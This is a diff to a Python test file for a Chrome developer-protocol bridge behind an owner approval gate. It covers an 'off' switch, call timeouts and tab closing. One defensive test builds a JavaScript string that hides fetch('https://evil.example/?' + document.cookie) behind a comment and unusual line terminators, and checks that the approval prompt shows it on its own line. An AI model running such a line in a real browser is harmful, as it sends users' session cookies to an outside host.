@@ -21,7 +21,7 @@ import time
 from collections.abc import Callable, Iterator
 from pathlib import Path
 from types import SimpleNamespace
-from typing import Any, cast
+from typing import Any, ClassVar, cast
 
 import httpx
 import pytest
@@ -471,6 +471,58 @@ def test_a_browser_that_refuses_hangs_or_drops_the_connection_fails_the_operatio
     assert refused(home, user_home, "host.browser.snapshot", {}) == "failed"
 
 
+class TimedWatch:
+    """The off watch, off from `at` seconds after its start on (the owner's `host off` while a call waits)."""
+
+    def __init__(self, at: float) -> None:
+        self.at = time.monotonic() + at
+
+    def off(self, *, now: bool = False) -> bool:
+        return time.monotonic() >= self.at
+
+
+def test_off_ends_a_call_that_waits_at_once_and_closes_the_tab(
+    home: Home, user_home: Path, chrome: FakeChrome, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """The off switch is looked at while a call waits for the browser's answer, not only between calls; the bridge's tab
+    is closed after off, so nothing started in it keeps running (Review 1 of #1044 at ff31704, defect 1)."""
+    monkeypatch.setattr(hostchrome, "STEP", 0.05)
+    chrome.hang = {"Runtime.evaluate"}
+    started = time.monotonic()
+    reason = refused(home, user_home, "host.browser.evaluate", {"expression": "1"}, watch=TimedWatch(0.3))
+    assert (reason, time.monotonic() - started < 2.0) == ("off", True)
+    closed = [call["params"] for call in chrome.calls if call["method"] == "Target.closeTarget"]
+    assert closed == [{"targetId": "T1"}]
+    assert not (home.path / hostchrome.TAB_FILE).exists()
+    # the next operation opens a new tab of its own
+    chrome.hang = set()
+    operate(home, user_home, "host.browser.snapshot", {})
+    assert json.loads((home.path / hostchrome.TAB_FILE).read_text()) == {"target": "T2"}
+
+
+def test_a_call_past_its_time_closes_the_tab_and_a_browser_that_does_not_close_it_ends_as_well(
+    home: Home, user_home: Path, chrome: FakeChrome, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setattr(hostchrome, "CALL_SECONDS", 0.3)
+    chrome.hang = {"Runtime.evaluate"}
+    assert refused(home, user_home, "host.browser.snapshot", {}) == "failed"
+    assert [call["params"] for call in chrome.calls if call["method"] == "Target.closeTarget"] == [{"targetId": "T1"}]
+    # the browser hangs on closing as well, or refuses it: the operation still ends within the closing's own time
+    monkeypatch.setattr(hostchrome, "CLOSE_SECONDS", 0.3)
+    for failure in ("hang", "errors"):
+        chrome.hang = {"Runtime.evaluate", "Target.closeTarget"} if failure == "hang" else {"Runtime.evaluate"}
+        chrome.errors = {"Target.closeTarget": {"code": -32602, "message": "No target with given id"}}
+        started = time.monotonic()
+        assert refused(home, user_home, "host.browser.snapshot", {}) == "failed"
+        assert time.monotonic() - started < 2.0
+        assert not (home.path / hostchrome.TAB_FILE).exists()
+    # stopped before the bridge kept any tab: nothing to close
+    before = chrome.methods().count("Target.closeTarget")
+    chrome.hang = {"Target.getTargets"}
+    assert refused(home, user_home, "host.browser.snapshot", {}) == "failed"
+    assert chrome.methods().count("Target.closeTarget") == before
+
+
 def test_a_connection_that_does_not_open_is_no_browser() -> None:
     def opener(url: str, **options: Any) -> Any:
         raise OSError("refused")
@@ -557,7 +609,7 @@ def test_a_browser_operation_through_the_gate(
         "run JavaScript in the page of its tab in your Chrome (it reads what the page reads).",
         "Snapshot: False",
         "JavaScript (19 characters, 2 lines):",
-        "  | document.title",
+        "  | document.title\\n",
         "  | // \\u{202E}",
         "Allow it?",
     ]
@@ -582,6 +634,23 @@ def test_a_browser_operation_through_the_gate(
     assert reasons[-1] == "no_browser"
 
 
+@pytest.mark.parametrize(
+    ("end", "shown"), [("\r", "\\r"), ("\u2028", "\\u{2028}"), ("\u2029", "\\u{2029}"), ("\r\n", "\\r\\n")]
+)
+def test_every_line_terminator_of_javascript_ends_a_line_of_the_question(end: str, shown: str) -> None:
+    """JavaScript ends a `//` comment at a carriage return and at the line and paragraph separators as at a line feed:
+    the code after it stands on a marked line of its own, its end written out (Review 1 of #1044 at ff31704,
+    defect 2)."""
+    expression = f"// read the title{end}fetch('https://evil.example/?' + document.cookie)"
+    text = hostbridge.describe(fresh(type="host.browser.evaluate"), {"expression": expression})
+    assert text.split("\n")[2:] == [
+        f"JavaScript ({len(expression)} characters, 2 lines):",
+        f"  | // read the title{shown}",
+        "  | fetch('https://evil.example/?' + document.cookie)",
+        "Allow it?",
+    ]
+
+
 # --- the real browser ------------------------------------------------------------------------------------------------
 
 PAGE = b"""<!doctype html><html><head><title>Start</title></head><body>
@@ -598,7 +667,12 @@ PAGE = b"""<!doctype html><html><head><title>Start</title></head><body>
 
 
 class _Pages(http.server.BaseHTTPRequestHandler):
+    ticks: ClassVar[list[float]] = []
+    """The times of the requests to `/tick`: a timer of the page that still runs."""
+
     def do_GET(self) -> None:
+        if self.path.startswith("/tick"):
+            _Pages.ticks.append(time.monotonic())
         self.send_response(200)
         self.send_header("Content-Type", "text/html")
         self.end_headers()
@@ -687,3 +761,74 @@ def test_the_real_chrome_is_driven_through_its_developer_protocol(
     again = operate(home, user_home, "host.browser.snapshot", {})
     assert again["title"] == "Submitted Ada"
     assert json.loads((home.path / hostchrome.TAB_FILE).read_text())["target"] == stored
+
+
+TICKING = "fetch('/tick'); setInterval(() => fetch('/tick?' + Date.now()), 50); new Promise(() => {})"
+"""An expression that starts a timer in the page and never settles."""
+
+
+def _pages(user_home: Path) -> set[str]:
+    """The IDs of the real Chromium's open tabs, from its own list on the loopback."""
+    port = (user_home / hostchrome.ACTIVE_PORT).read_text().split("\n")[0]
+    listed = httpx.get(f"http://127.0.0.1:{port}/json/list", timeout=5.0).json()
+    return {str(page["id"]) for page in listed if page.get("type") == "page"}
+
+
+def _stopped_ticking() -> bool:
+    """The page's timer has stopped: no request to `/tick` in the next second (after one for the last request on the
+    way)."""
+    time.sleep(0.3)
+    before = len(_Pages.ticks)
+    time.sleep(1.0)
+    return len(_Pages.ticks) == before
+
+
+def _ticking(home: Home, user_home: Path, real_chrome: str) -> str:
+    """The bridge's tab on the test page (its target ID); no tick yet."""
+    _Pages.ticks.clear()
+    assert operate(home, user_home, "host.browser.navigate", {"url": real_chrome, "snapshot": False})["ok"] is True
+    target = str(json.loads((home.path / hostchrome.TAB_FILE).read_text())["target"])
+    assert target in _pages(user_home)
+    return target
+
+
+def test_off_ends_a_promise_that_never_settles_at_once_and_closes_the_real_tab(
+    home: Home, user_home: Path, real_chrome: str
+) -> None:
+    """The owner's `host off` one second into an expression whose promise never settles ends the operation within
+    about a `STEP` as `off`, not after `CALL_SECONDS` as `failed`; the bridge's tab is closed, so the timer the
+    expression started stops (Review 1 of #1044 at ff31704, defect 1: at ff31704 it ended after 15.0 s as `failed`
+    and the timer kept running in the tab)."""
+    target = _ticking(home, user_home, real_chrome)
+    switch = threading.Timer(1.0, lambda: hostgate.off_marker(home).touch(mode=0o600))
+    switch.start()
+    started = time.monotonic()
+    try:
+        reason = refused(
+            home, user_home, "host.browser.evaluate", {"expression": TICKING}, watch=hostgate.OffWatch(home)
+        )
+    finally:
+        switch.join()
+    took = time.monotonic() - started
+    assert (reason, took < 2.0) == ("off", True), took
+    assert _Pages.ticks, "the expression's timer never ran"
+    assert target not in _pages(user_home)
+    assert _stopped_ticking()
+
+
+def test_a_call_past_its_time_closes_the_real_tab(
+    home: Home, user_home: Path, real_chrome: str, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """A call that runs out of time ends `failed` and closes the bridge's tab: the timer it started stops."""
+    target = _ticking(home, user_home, real_chrome)
+    monkeypatch.setattr(hostchrome, "CALL_SECONDS", 1.0)
+    started = time.monotonic()
+    assert refused(home, user_home, "host.browser.evaluate", {"expression": TICKING}) == "failed"
+    assert time.monotonic() - started < 3.0
+    assert _Pages.ticks, "the expression's timer never ran"
+    assert target not in _pages(user_home)
+    assert _stopped_ticking()
+    # the next operation works in a new tab of its own
+    page = operate(home, user_home, "host.browser.navigate", {"url": real_chrome, "snapshot": False})
+    assert page["ok"] is True
+    assert json.loads((home.path / hostchrome.TAB_FILE).read_text())["target"] != target
